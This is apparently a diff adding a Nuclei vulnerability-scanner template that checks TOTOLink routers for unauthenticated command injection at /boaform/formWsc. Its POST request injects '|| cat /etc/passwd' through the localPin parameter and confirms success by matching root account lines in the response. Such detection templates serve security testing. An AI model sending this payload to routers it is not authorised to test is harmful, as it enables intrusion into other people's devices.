@@ -1,0 +1,49 @@
+id: totolink-boaform-rce
+name: TOTOLink Router - Remote Command Execution
+author: ritikchaddha
+severity: critical
+description: TOTOLink routers are vulnerable to unauthenticated remote command execution via the /boaform/formWsc endpoint. An attacker can inject OS commands through the localPin parameter.
+tags:
+- totolink
+- rce
+- router
+- boaform
+- vuln
+- nuclei
+references:
+- https://github.com/fizz-is-on-the-way/Iot_vuls/blob/main/N150RT/RCE_formWsc/README.md
+info:
+  cwe-id: CWE-78
+  imported-from: nuclei
+  limitations: Every step is sent even when an earlier one did not match; it is reported only when all of them did.
+requests:
+- raw:
+  - 'GET / HTTP/1.1
+
+    Host: {{Host}}
+
+
+    '
+  redirects: false
+- raw:
+  - 'POST /boaform/formWsc HTTP/1.1
+
+    Host: {{Host}}
+
+    Content-Type: application/x-www-form-urlencoded
+
+
+    targetAPMac=001A2B3C4D5E&targetAPSsid=3232&submit-url=aaaaaa&localPin=aaaa%20||%20cat%20/etc/passwd'
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: regex
+    regex:
+    - (?-ms:root:.*:0:0:)
+  - type: status
+    status:
+    - 200
+  - type: dsl
+    condition: and
+    dsl:
+    - ((status_code_1 == 200) && contains(tolower(body_1), "totolink"))
